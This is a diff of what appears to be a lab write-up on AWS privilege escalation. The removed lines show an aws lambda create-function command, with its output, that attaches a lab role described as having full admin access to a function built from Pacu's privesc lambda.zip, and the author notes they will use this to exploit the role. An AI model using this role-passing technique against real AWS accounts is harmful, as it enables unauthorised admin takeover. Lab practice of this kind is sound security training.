@@ -254,39 +254,7 @@ But now looking at the attached policy for this new role i assumed i see it has 
 # Full admin access
 
 ```python
-❯❯❯ aws lambda create-function \
-  --function-name debug-helper \
-  --runtime python3.12 \
-  --role arn:aws:iam::102156247277:role/cg-debug-role-lab \
-  --handler lambda_function.lambda_handler \
-  --zip-file fileb:///home/kali/.local/share/pipx/venvs/pacu/lib/python3.14/site-packages/pacu/modules/iam__privesc_scan/lambda.zip \
-  --profile lambdaManager                                   
-{
-    "FunctionName": "debug-helper",
-    "FunctionArn": "arn:aws:lambda:us-east-1:102156247277:function:debug-helper",
-    "Runtime": "python3.12",
-    "Role": "arn:aws:iam::102156247277:role/cg-debug-role-lab",
-    "Handler": "lambda_function.lambda_handler",
-    "CodeSize": 12593879,
-    "Description": "",
-    "Timeout": 3,
-    "MemorySize": 128,
-    "LastModified": "2026-12-15T20:04:20.276+0000",
-    "CodeSha256": "NpZF+ijmiBFb0uFDditJg13txXJHxMBzFdBHv5e9RPU=",
-    "Version": "$LATEST",
-    "TracingConfig": {
-        "Mode": "PassThrough"
-    },
-    "RevisionId": "a0371641-c4c6-4f9d-936d-71b3e46944c7",
-    "State": "Pending",
-    "StateReason": "The function is being created.",
-    "StateReasonCode": "Creating",
-    "PackageType": "Zip",
-    "Architectures": [
-        "x86_64"
-    ],
-    "EphemeralStorage": {
-        "Size": 512
+
 ```
 
 Ill use the pre made lambda zip in pacu to exploit this rather than making my own
